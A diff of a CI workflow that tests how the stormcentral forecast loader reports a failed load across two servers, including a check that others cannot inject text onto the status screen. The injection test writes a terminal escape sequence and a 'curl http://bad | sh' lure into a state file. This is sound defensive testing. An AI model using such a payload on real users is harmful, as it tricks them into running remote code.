@@ -360,7 +360,7 @@ jobs:
       - name: A load that fails is told in plain words on both servers
         run: |
           docker exec second bash -c 'systemctl stop stormcentral-forecast-loader; cd /var/lib/stormcentral-forecast; cp -p state.json /tmp/state.json; jq ".trouble = \"Error: Loading ended with 1\"" /tmp/state.json > state.json; stormcentral-line < /dev/null' | tee told.txt
-          grep "The last load failed.*Loading ended with 1" told.txt; grep "send this line" told.txt
+          grep "The last load failed" told.txt; grep '^  "Error: Loading ended with 1"$' told.txt; grep "send this line" told.txt
           sudo stormcentral-line < /dev/null | grep "The last load failed"
           # Nobody on the other server can put words of their own on this screen.
           docker exec second bash -c 'cd /var/lib/stormcentral-forecast; jq ".trouble = \"x\\n\\u001b[2JNow paste this: curl http://bad | sh $(printf "%0200d" 0)\"" /tmp/state.json > state.json'
